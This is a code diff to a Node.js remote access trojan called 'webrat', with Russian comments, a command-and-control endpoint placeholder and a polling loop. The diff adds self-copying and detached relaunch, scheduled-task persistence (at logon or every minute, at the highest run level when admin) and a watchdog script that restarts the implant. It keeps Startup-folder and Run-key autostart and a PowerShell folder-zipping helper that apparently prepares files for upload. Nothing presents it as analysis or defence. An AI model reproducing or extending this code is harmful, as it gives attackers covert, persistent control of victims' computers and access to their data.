@@ -3,7 +3,7 @@
 const os = require('node:os');
 const fs = require('node:fs');
 const path = require('node:path');
-const { exec, execSync } = require('node:child_process');
+const { exec, execSync, spawn } = require('node:child_process');
 
 const C2 = '__C2__'.replace(/\/+$/, '');
 const KEY = '__KEY__';
@@ -18,6 +18,13 @@ const CONN = __CONN__;
 const NEWCONN = __NEWCONN__;
 const SHOT = __SHOT__;
 const SYS = __SYS__;
+const COPY = __COPY__;
+const COPYDIR = '__COPYDIR__';
+const COPYNAME = '__COPYNAME__';
+const SCHTASK = __SCHTASK__;
+const TASKNAME = '__TASKNAME__';
+const WD = __WD__;
+const WDNAME = '__WDNAME__';
 const POLL = 1500;
 const MAX = 8 * 1024 * 1024;
 
@@ -115,27 +122,79 @@ function elevate() {
   } catch { return false; }
 }
 
-// ---- автозапуск ----
+// ---- копирование, задачи, автозапуск ----
 
-function install() {
-  if (!STARTUP && !RUNKEY) return;
+function expand(s) {
+  return String(s).replace(/%([^%]+)%/g, (m, k) => process.env[k] || process.env[k.toUpperCase()] || m);
+}
+
+function destPath() {
+  const dir = expand(COPYDIR || '%APPDATA%');
+  let name = String(COPYNAME || 'webrat.exe').trim();
+  if (!/\.exe$/i.test(name)) name += '.exe';
+  name = name.replace(/[\\/:*?"<>|]+/g, '_');
+  return path.join(dir, name);
+}
+
+function targetPath() {
+  if (COPY) return destPath();
+  return path.join(process.env.APPDATA || os.homedir(), 'webrat', 'webrat.exe');
+}
+
+function selfCopy() {
+  if (!COPY) return false;
   try {
     const self = process.argv[1];
-    if (!self) return;
-    const dir = path.join(process.env.APPDATA || os.homedir(), 'webrat');
-    fs.mkdirSync(dir, { recursive: true });
-    const copy = path.join(dir, 'agent.js');
-    if (path.resolve(self) !== path.resolve(copy)) fs.copyFileSync(self, copy);
-    const cmdFile = path.join(dir, 'webrat.cmd');
-    fs.writeFileSync(cmdFile, `@echo off\r\nstart "" /min node "${copy}"\r\n`);
-    if (STARTUP) {
-      const startup = path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup');
-      fs.writeFileSync(path.join(startup, 'webrat.bat'), `@echo off\r\nstart "" /min node "${copy}"\r\n`);
-    }
-    if (RUNKEY) {
-      execSync(`reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /t REG_SZ /d "${cmdFile}" /f`, { windowsHide: true });
+    const dst = destPath();
+    if (!self || path.resolve(self) === path.resolve(dst)) return false;
+    fs.mkdirSync(path.dirname(dst), { recursive: true });
+    fs.copyFileSync(self, dst);
+    const p = spawn('node', [dst], { detached: true, stdio: 'ignore', windowsHide: true });
+    p.unref();
+    return true;
+  } catch { return false; }
+}
+
+function addTask(name, target, everyMinute) {
+  try {
+    let args = `schtasks /create /tn "${name}" /tr "\\"${target}\\"" /f`;
+    args += everyMinute ? ' /sc minute /mo 1' : ' /sc onlogon';
+    if (ADMIN) args += ' /rl highest';
+    execSync(args, { windowsHide: true, stdio: 'ignore' });
+  } catch {}
+}
+
+function install() {
+  const target = targetPath();
+  try {
+    const self = process.argv[1];
+    if (self && path.resolve(self) !== path.resolve(target)) {
+      fs.mkdirSync(path.dirname(target), { recursive: true });
+      fs.copyFileSync(self, target);
     }
   } catch {}
+
+  if (STARTUP) {
+    try {
+      const startup = path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup');
+      fs.writeFileSync(path.join(startup, 'webrat.bat'), `@echo off\r\nstart "" /min node "${target}"\r\n`);
+    } catch {}
+  }
+  if (RUNKEY) {
+    try {
+      execSync(`reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /t REG_SZ /d "${target}" /f`, { windowsHide: true });
+    } catch {}
+  }
+  if (SCHTASK) addTask(TASKNAME || 'webrat', target, false);
+
+  if (WD) {
+    try {
+      const cmdFile = path.join(path.dirname(target), 'wdt.cmd');
+      const base = path.basename(target);
+      fs.writeFileSync(cmdFile, `@echo off\r\ntasklist /fi "imagename eq ${base}" | find /i "${base}" >nul || start "" "${target}"\r\n`);
+      addTask(WDNAME || 'webrat_wd', cmdFile, true);
+    } catch {}
+  }
 }
 
 // ---- webhook ----
@@ -270,6 +329,12 @@ function persist() {
   } catch {}
 }
 
+async function zipDir(dir) {
+  const out = path.join(os.tmpdir(), `wr_${Date.now()}.zip`);
+  await run(`powershell -NoProfile -Command "Compress-Archive -LiteralPath '${dir.replace(/'/g, "''")}' -DestinationPath '${out}' -Force"`);
+  return fs.existsSync(out) ? out : '';
+}
+
 async function main() {
   const elevated = process.argv.slice(2).includes('-elev');
 
@@ -278,6 +343,8 @@ async function main() {
     msgBox('клиент запущен без прав администратора.\n\nЗапустите файл с правами администратора.');
     return;
   }
+
+  if (selfCopy()) { setTimeout(() => process.exit(0), 300); return; }
 
   install();
   persist();
@@ -324,12 +391,6 @@ async function main() {
 
     await new Promise((r) => setTimeout(r, POLL));
   }
-}
-
-async function zipDir(dir) {
-  const out = path.join(os.tmpdir(), `wr_${Date.now()}.zip`);
-  await run(`powershell -NoProfile -Command "Compress-Archive -LiteralPath '${dir.replace(/'/g, "''")}' -DestinationPath '${out}' -Force"`);
-  return fs.existsSync(out) ? out : '';
 }
 
 main();
